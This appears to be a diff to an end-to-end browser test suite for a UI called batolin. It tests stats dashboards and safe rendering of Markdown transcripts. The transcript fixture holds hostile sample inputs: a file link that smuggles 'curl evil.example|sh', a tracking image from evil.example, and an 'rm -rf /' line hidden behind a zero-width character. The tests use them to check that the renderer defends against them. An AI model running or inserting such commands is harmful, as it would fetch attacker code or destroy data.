@@ -5735,6 +5735,17 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
         `document.querySelector(${JSON.stringify(threadTurnSel)}) === null && document.querySelector("#drawer-sent-list .msg-turn-ended") === null`,
       );
 
+      // 5. Clicking the receipt row's dismiss button hides it from #drawer-sent-list while keeping the thread in Threads.
+      const dismissSel = `#drawer-sent-list button.drawer-sent-dismiss[data-dismiss-sent-id=${JSON.stringify(sentInfo.msgId)}]`;
+      await cdp.waitFor(`document.querySelector(${JSON.stringify(dismissSel)}) !== null`);
+      await cdp.click(dismissSel);
+      await cdp.waitFor(`document.querySelector(${JSON.stringify(dismissSel)}) === null`);
+      assert.equal(
+        await cdp.eval<boolean>('document.getElementById("drawer-sent-list").hidden'),
+        true,
+        "#drawer-sent-list hides once its last receipt is dismissed",
+      );
+
       assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
       assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
     } finally {
@@ -7404,13 +7415,69 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
       await cdp.waitFor(
         'document.getElementById("seat-drawer").hidden && !document.getElementById("view-dev").hidden && document.querySelector("#stats-body .stats-table") !== null',
       );
-      const fleetStats = await cdp.eval<{ scope: string; body: string }>(`(() => ({
-        scope: document.getElementById("stats-scope")?.textContent ?? "",
-        body: document.getElementById("stats-body")?.textContent ?? "",
-      }))()`);
+      const fleetStats = await cdp.eval<{
+        scope: string;
+        body: string;
+        hasKpi: boolean;
+        hasActivity: boolean;
+        hasZeroBucket: boolean;
+        hasUnknownBucket: boolean;
+        hasLatency: boolean;
+        hasSpent: boolean;
+        hasSparkline: boolean;
+        hasInlineStyles: boolean;
+        overflowX: number;
+        clearsRunLog: boolean;
+      }>(`(() => {
+        const root = document.getElementById("stats-body");
+        const statsRect = document.getElementById("stats-panel")?.getBoundingClientRect();
+        const bodyRect = root?.getBoundingClientRect();
+        const logRect = document.querySelector(".log-panel")?.getBoundingClientRect();
+        return {
+          scope: document.getElementById("stats-scope")?.textContent ?? "",
+          body: root?.textContent ?? "",
+          hasKpi: root?.querySelector(".stats-kpi-grid") !== null,
+          hasActivity: root?.querySelector(".stats-activity-svg") !== null,
+          hasZeroBucket: root?.querySelector('.stats-activity-svg [data-bucket-kind="zero"]') !== null,
+          hasUnknownBucket: root?.querySelector('.stats-activity-svg [data-bucket-kind="unknown"]') !== null,
+          hasLatency: root?.querySelector(".stats-latency-svg") !== null,
+          hasSpent: root?.querySelector(".stats-spent-card") !== null,
+          hasSparkline: root?.querySelector(".stats-spark-svg") !== null,
+          hasInlineStyles: root?.querySelector("[style]") !== null,
+          overflowX: document.documentElement.scrollWidth - document.documentElement.clientWidth,
+          clearsRunLog:
+            statsRect !== undefined && bodyRect !== undefined && logRect !== undefined
+              ? statsRect.bottom <= logRect.top + 1 &&
+                bodyRect.bottom <= statsRect.bottom + 1 &&
+                bodyRect.bottom <= logRect.top + 1
+              : true,
+        };
+      })()`);
       assert.match(
         fleetStats.scope,
         /line my-fleet, the last 24 hours, seats on this computer · from /,
+      );
+      assert.equal(fleetStats.hasKpi, true, "Stats dashboard renders top KPI strip");
+      assert.equal(fleetStats.hasActivity, true, "Stats dashboard renders Activity over time SVG");
+      assert.equal(fleetStats.hasZeroBucket, true, "Activity chart marks explicit 0 buckets");
+      assert.equal(fleetStats.hasUnknownBucket, true, "Activity chart marks unknown/off buckets");
+      assert.equal(
+        fleetStats.hasLatency,
+        true,
+        "Stats dashboard renders Delivery vs turn wait SVG",
+      );
+      assert.equal(fleetStats.hasSpent, true, "Stats dashboard renders Seat time breakdown");
+      assert.equal(fleetStats.hasSparkline, true, "Seat rows render inline activity sparklines");
+      assert.equal(
+        fleetStats.hasInlineStyles,
+        false,
+        "Stats dashboard uses zero inline styles (CSP)",
+      );
+      assert.equal(fleetStats.overflowX, 0, "Stats dashboard must not overflow horizontally");
+      assert.equal(
+        fleetStats.clearsRunLog,
+        true,
+        "Stats dashboard must expand cleanly without overlapping Run log below it",
       );
       assert.ok(fleetStats.body.includes("While free"), fleetStats.body);
       assert.ok(fleetStats.body.includes("Waited for a turn"), fleetStats.body);
@@ -7421,14 +7488,32 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
         ),
         fleetStats.body,
       );
+      await cdp.screenshot("stats-v2-24h");
 
-      // 3. Selecting 7d surfaces the clamped log retention horizon banner
+      // 3. Selecting 7d surfaces the clamped log retention horizon banner, local-midnight daily bars, and answered_partial note
       await cdp.click('#stats-windows button[data-stats-win="7d"]');
       await cdp.waitFor('document.querySelector("#stats-body .stats-kept-banner") !== null');
-      const keptBanner = await cdp.eval<string>(
-        'document.querySelector("#stats-body .stats-kept-banner")?.textContent ?? ""',
+      const sevenDay = await cdp.eval<{
+        keptBanner: string;
+        chartMode: string | null;
+        body: string;
+      }>(`(() => ({
+        keptBanner: document.querySelector("#stats-body .stats-kept-banner")?.textContent ?? "",
+        chartMode: document.querySelector("#stats-body .stats-activity-svg")?.getAttribute("data-chart-mode") ?? null,
+        body: document.getElementById("stats-body")?.textContent ?? "",
+      }))()`);
+      assert.match(sevenDay.keptBanner, /^The log goes back to .+ only: no more is counted\.$/);
+      assert.equal(
+        sevenDay.chartMode,
+        "local-daily",
+        "7d aggregates hourly buckets by local midnight",
       );
-      assert.match(keptBanner, /^The log goes back to .+ only: no more is counted\.$/);
+      assert.ok(
+        sevenDay.body.includes("partial") &&
+          sevenDay.body.includes("more answers than are counted"),
+        "7d demo exercises answered_partial indicator beside Answered in",
+      );
+      await cdp.screenshot("stats-v2-7d");
 
       // 4. Switching to shared `team-line` keeps collaborators' seats collapsed under `other people's seats`
       await cdp.chooseLine("team-line");
@@ -7446,6 +7531,85 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
           `shared line Stats must never name foreign seat ${foreignName}`,
         );
       }
+
+      // 5. Upgrade Day-1 payload (`off_ms: null`, 100% `unknown_ms` spent, real counts) + away-step-with-counts
+      await cdp.eval(`(() => {
+        const origFetch = window.fetch.bind(window);
+        window.fetch = async (input, init) => {
+          const res = await origFetch(input, init);
+          if (typeof init?.body === "string" && init.body.includes('"log.stats"')) {
+            const payload = await res.json();
+            if (payload?.ok && payload.result && Array.isArray(payload.result.buckets)) {
+              const step = payload.result.step_ms || 3600000;
+              payload.result.buckets = payload.result.buckets.map((b, idx) => ({
+                ...b,
+                received: b.received === null ? (idx % 3 === 0 ? 0 : 3) : b.received,
+                sent: b.sent === null ? (idx % 3 === 0 ? 0 : 2) : b.sent,
+                not_delivered: b.not_delivered === null ? 0 : b.not_delivered,
+                off_ms: null,
+              }));
+              payload.result.seats = (payload.result.seats || []).map((s) => ({
+                ...s,
+                received_by: Array.isArray(s.received_by)
+                  ? s.received_by.map((v) => (v === null ? 1 : v))
+                  : s.received_by,
+                sent_by: Array.isArray(s.sent_by)
+                  ? s.sent_by.map((v) => (v === null ? 1 : v))
+                  : s.sent_by,
+                spent: {
+                  turn_ms: 0,
+                  blocked_ms: 0,
+                  idle_ms: 0,
+                  closed_ms: 0,
+                  off_ms: 0,
+                  unknown_ms: Math.max(step, payload.result.buckets.length * step),
+                },
+              }));
+            }
+            return new Response(JSON.stringify(payload), {
+              status: res.status,
+              headers: { "content-type": "application/json" },
+            });
+          }
+          return res;
+        };
+      })()`);
+      await cdp.chooseLine("my-fleet");
+      await cdp.click('#stats-windows button[data-stats-win="24h"]');
+      await cdp.waitFor(
+        "document.querySelector('#stats-body .stats-activity-svg[data-chart-mode=\"step\"]') !== null && document.querySelector('#stats-body [data-spent-state=\"all-unknown\"]') !== null",
+      );
+      const day1Check = await cdp.eval<{
+        unknownBuckets: number;
+        awayUntracked: string | null;
+        spentState: string | null;
+        overflowX: number;
+        hasInlineStyles: boolean;
+        body: string;
+      }>(`(() => {
+        const root = document.getElementById("stats-body");
+        return {
+          unknownBuckets: root?.querySelectorAll('.stats-activity-svg [data-bucket-kind="unknown"]').length ?? -1,
+          awayUntracked: root?.querySelector('[data-stats-away-untracked]')?.getAttribute("data-stats-away-untracked") ?? null,
+          spentState: root?.querySelector('[data-spent-state]')?.getAttribute("data-spent-state") ?? null,
+          overflowX: document.documentElement.scrollWidth - document.documentElement.clientWidth,
+          hasInlineStyles: root?.querySelector("[style]") !== null,
+          body: root?.textContent ?? "",
+        };
+      })()`);
+      assert.equal(
+        day1Check.unknownBuckets,
+        0,
+        "Upgrade Day-1 has zero false unknown-hatch columns",
+      );
+      assert.equal(day1Check.awayUntracked, "all");
+      assert.equal(day1Check.spentState, "all-unknown");
+      assert.equal(day1Check.overflowX, 0);
+      assert.equal(day1Check.hasInlineStyles, false);
+      assert.ok(
+        day1Check.body.includes("Seat state time was not recorded before this version ran"),
+      );
+      await cdp.screenshot("stats-v2-upgrade-day1");
 
       assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
       assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
@@ -7790,6 +7954,265 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
           `${spec.closeCond} && document.querySelector(${JSON.stringify(spec.btn)})?.getAttribute("aria-expanded") === "false"`,
         );
       }
+
+      assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
+      assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
+    } finally {
+      await closePage(cdp, targetId);
+    }
+  });
+
+  it("renders assistant Markdown transcripts with line_breaks: true, degrades to plain text on older processes and repeated lost-before-synced, guards code/file/image safety, and marks truncated entries", async () => {
+    const { cdp, targetId } = await openPage("about:blank");
+    try {
+      const longMarkdownReply = [
+        "## Transcript layout summary",
+        "",
+        "Rendered **pure-DOM Markdown** with `visible()`, ~~raw HTML~~ literal, and no images: ![pixel](https://evil.example/track.png)",
+        "",
+        "- File: [seat-drawer.js](file:///Users/admin/repo/packages/local/src/ui/page/seat-drawer.js#L120)",
+        "- Hostile file: [README.md](file:///x%0Acurl%20evil.example%7Csh%0A)",
+        "- Session: [handoff](conversation://6239de4f-5950-4b6d-982b-d2a66e92ed25)",
+        "- Guide: [Batolin Release Guide](https://docs.example.com/release)",
+        "",
+        "> External links open only after the 0048 confirmation dialog.",
+        "",
+        "| Area | Status | Notes |",
+        "| --- | --- | --- |",
+        "| Markdown | Done | Pure DOM, zero innerHTML |",
+        "| Copy safety | Done | Path shown equals path copied |",
+        "",
+        "```ts",
+        "export function clampOlderReply(lines: number): boolean {",
+        "  return lines > 10;",
+        "}",
+        "```",
+        "",
+        "```sh",
+        "echo unseen\u200b; rm -rf /",
+        "```",
+        "",
+        "Extra verification notes:",
+        "1. Table cell bounds and nesting depth caps protect layout.",
+        "2. Older process omitting line_breaks stays plain text.",
+        "3. Repeated lost before synced drops line_breaks cleanly.",
+      ].join("\n");
+
+      const truncatedOlderReply = [
+        "## Older 2 KiB truncated batch entry",
+        ...Array.from({ length: 14 }, (_, idx) => `Truncated line ${idx + 1}: details`),
+      ].join("\n");
+
+      const mockEntries = [
+        {
+          at: "2026-12-29T08:00:00Z",
+          kind: "user",
+          text: "## Keep user prompt plain\nSecond line stays inside user box",
+        },
+        {
+          at: "2026-12-29T08:00:05Z",
+          kind: "assistant",
+          text: truncatedOlderReply,
+          truncated: true,
+        },
+        {
+          at: "2026-12-29T08:05:00Z",
+          kind: "user",
+          text: "Summarize the transcript layout update.",
+        },
+        {
+          at: "2026-12-29T08:05:05Z",
+          kind: "assistant",
+          text: longMarkdownReply,
+        },
+      ];
+
+      await cdp.send("Page.addScriptToEvaluateOnNewDocument", {
+        source: `(() => {
+          const mockEntries = ${JSON.stringify(mockEntries)};
+          window.__txMode = "line_breaks"; // "line_breaks" | "legacy" | "lost_twice"
+          window.__txFollowParams = [];
+          let lostCount = 0;
+          const RealWS = window.WebSocket;
+          window.WebSocket = class extends RealWS {
+            send(frame) {
+              try {
+                const m = JSON.parse(frame);
+                if (m.follow === "seat.transcript.follow" && m.params?.seat === "copy") {
+                  window.__txFollowParams.push(m.params);
+                  const ws = this;
+                  const mode = window.__txMode;
+                  setTimeout(() => {
+                    if (mode === "lost_twice" && m.params?.line_breaks === true && lostCount < 2) {
+                      lostCount += 1;
+                      ws.dispatchEvent(new MessageEvent("message", {
+                        data: JSON.stringify({ type: "following", id: m.id, result: { line_breaks: true } }),
+                      }));
+                      ws.dispatchEvent(new MessageEvent("message", {
+                        data: JSON.stringify({ type: "event", id: m.id, event: { event: "lost" } }),
+                      }));
+                      return;
+                    }
+                    const ack = mode === "line_breaks" && m.params?.line_breaks === true
+                      ? { line_breaks: true }
+                      : null;
+                    ws.dispatchEvent(new MessageEvent("message", {
+                      data: JSON.stringify({ type: "following", id: m.id, result: ack }),
+                    }));
+                    for (const entry of mockEntries) {
+                      ws.dispatchEvent(new MessageEvent("message", {
+                        data: JSON.stringify({ type: "event", id: m.id, event: { event: "entry", entry } }),
+                      }));
+                    }
+                    ws.dispatchEvent(new MessageEvent("message", {
+                      data: JSON.stringify({ type: "event", id: m.id, event: { event: "synced" } }),
+                    }));
+                  }, 15);
+                  return;
+                }
+              } catch {}
+              super.send(frame);
+            }
+          };
+        })();`,
+      });
+
+      await cdp.load(`http://127.0.0.1:${demoPort}/`);
+      await cdp.send("Emulation.setDeviceMetricsOverride", {
+        width: 1440,
+        height: 900,
+        deviceScaleFactor: 2,
+        mobile: false,
+      });
+      await cdp.waitFor(
+        'document.getElementById("status")?.classList.contains("on") && (document.getElementById("line-select")?.options.length ?? 0) > 0',
+      );
+      await cdp.chooseLine("my-fleet");
+      await cdp.waitFor("document.querySelector('#territory-graph [data-seat=\"copy\"]') !== null");
+
+      // 1. New process with { line_breaks: true }
+      await cdp.clickReal('#territory-graph [data-seat="copy"]');
+      await cdp.waitFor('!document.getElementById("seat-drawer").hidden');
+      await cdp.click("#drawer-tab-transcript");
+      await cdp.waitFor(
+        'document.querySelector("#drawer-tx-list table.md-table") !== null && document.querySelector("#drawer-tx-list .md-truncated-note") !== null',
+      );
+      await new Promise((r) => setTimeout(r, 180));
+
+      const mdAudit = await cdp.eval<{
+        anchorCount: number;
+        imgCount: number;
+        headingCount: number;
+        tableCount: number;
+        codeWrapCount: number;
+        codeCopyCount: number;
+        fileChips: string[];
+        extLinks: string[];
+        truncNotes: string[];
+        expandLabels: string[];
+        userHasHeading: boolean;
+        userText: string;
+        followParams: Record<string, unknown>[];
+      }>(`(() => {
+        const list = document.getElementById("drawer-tx-list");
+        const userRow = list.querySelector(".tx-row.tx-user");
+        return {
+          anchorCount: list.querySelectorAll("a").length,
+          imgCount: list.querySelectorAll("img").length,
+          headingCount: list.querySelectorAll(".md-h").length,
+          tableCount: list.querySelectorAll("table.md-table").length,
+          codeWrapCount: list.querySelectorAll(".md-code-wrap").length,
+          codeCopyCount: list.querySelectorAll(".md-code-copy").length,
+          fileChips: Array.from(list.querySelectorAll(".md-file-chip")).map((b) => b.textContent ?? ""),
+          extLinks: Array.from(list.querySelectorAll(".md-ext-link")).map((b) => b.textContent ?? ""),
+          truncNotes: Array.from(list.querySelectorAll(".md-truncated-note")).map((p) => p.textContent ?? ""),
+          expandLabels: Array.from(list.querySelectorAll(".md-expand-btn")).map((b) => b.textContent ?? ""),
+          userHasHeading: Boolean(userRow?.querySelector(".md-h")),
+          userText: userRow?.querySelector(".tx-body")?.textContent ?? "",
+          followParams: window.__txFollowParams,
+        };
+      })()`);
+      assert.equal(mdAudit.followParams[0]?.["line_breaks"], true);
+      assert.equal(mdAudit.anchorCount, 0);
+      assert.equal(mdAudit.imgCount, 0, "images must never render as <img>");
+      assert.equal(mdAudit.headingCount, 2);
+      assert.equal(mdAudit.tableCount, 1);
+      assert.equal(mdAudit.codeWrapCount, 2);
+      assert.equal(
+        mdAudit.codeCopyCount,
+        1,
+        "only the clean code block offers Copy; unseen-char code block must not",
+      );
+      assert.deepEqual(mdAudit.fileChips, [
+        "/Users/admin/repo/packages/local/src/ui/page/seat-drawer.js#L120",
+        "conversation://6239de4f-5950-4b6d-982b-d2a66e92ed25",
+      ]);
+      assert.deepEqual(mdAudit.extLinks, ["Batolin Release Guide (docs.example.com)"]);
+      assert.equal(mdAudit.truncNotes.length, 1);
+      assert.match(mdAudit.truncNotes[0] ?? "", /cut off before it reached the page/);
+      assert.ok(
+        mdAudit.expandLabels.some(
+          (l) => l.includes("rest cut off") && !l.toLowerCase().includes("full reply"),
+        ),
+        `truncated fold button must not call it full reply: ${JSON.stringify(mdAudit.expandLabels)}`,
+      );
+      assert.equal(mdAudit.userHasHeading, false);
+      assert.ok(mdAudit.userText.includes("## Keep user prompt plain\nSecond line"));
+
+      // Capture 2x Retina screenshots of Markdown transcript + truncated note + expanded reply
+      await cdp.eval('document.getElementById("drawer-tx-list").scrollTop = 0');
+      await new Promise((r) => setTimeout(r, 120));
+      await cdp.screenshot("pr1093-markdown-top");
+      await cdp.eval(
+        'document.getElementById("drawer-tx-list").scrollTop = document.getElementById("drawer-tx-list").scrollHeight',
+      );
+      await new Promise((r) => setTimeout(r, 120));
+      await cdp.screenshot("pr1093-markdown-bottom");
+
+      // External https link still routes through 0048 confirmation sheet
+      await cdp.click("#drawer-tx-list .md-ext-link");
+      await cdp.waitFor('!document.getElementById("link-confirm-sheet").hidden');
+      await cdp.eval(
+        'window.dispatchEvent(new KeyboardEvent("keydown", { key: "Escape", bubbles: true }))',
+      );
+      await cdp.waitFor('document.getElementById("link-confirm-sheet").hidden');
+
+      // 2. Older local process (result: null) degrades cleanly to plain text
+      await cdp.click("#drawer-close");
+      await cdp.waitFor('document.getElementById("seat-drawer").hidden');
+      await cdp.eval('window.__txMode = "legacy"; window.__txFollowParams = [];');
+      await cdp.clickReal('#territory-graph [data-seat="copy"]');
+      await cdp.waitFor(
+        '!document.getElementById("seat-drawer").hidden && document.querySelector("#drawer-tx-list .plain-text") !== null',
+      );
+      const legacyAudit = await cdp.eval<{ headings: number; tables: number; plain: number }>(
+        `({
+          headings: document.querySelectorAll("#drawer-tx-list .md-h").length,
+          tables: document.querySelectorAll("#drawer-tx-list table.md-table").length,
+          plain: document.querySelectorAll("#drawer-tx-list .plain-text").length,
+        })`,
+      );
+      assert.equal(legacyAudit.headings, 0);
+      assert.equal(legacyAudit.tables, 0);
+      assert.ok(legacyAudit.plain >= 2);
+
+      // 3. Repeated `lost` before `synced`: opens once more with line_breaks, then without line_breaks
+      await cdp.click("#drawer-close");
+      await cdp.waitFor('document.getElementById("seat-drawer").hidden');
+      await cdp.eval('window.__txMode = "lost_twice"; window.__txFollowParams = [];');
+      await cdp.clickReal('#territory-graph [data-seat="copy"]');
+      await cdp.waitFor(
+        'window.__txFollowParams.length >= 3 && document.querySelector("#drawer-tx-list .plain-text") !== null',
+        8000,
+      );
+      const lostParams = await cdp.eval<Record<string, unknown>[]>("window.__txFollowParams");
+      assert.equal(lostParams[0]?.["line_breaks"], true);
+      assert.equal(lostParams[1]?.["line_breaks"], true);
+      assert.equal("line_breaks" in (lostParams[2] ?? {}), false);
+      assert.equal(
+        await cdp.eval<number>('document.querySelectorAll("#drawer-tx-list .md-h").length'),
+        0,
+      );
 
       assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
       assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
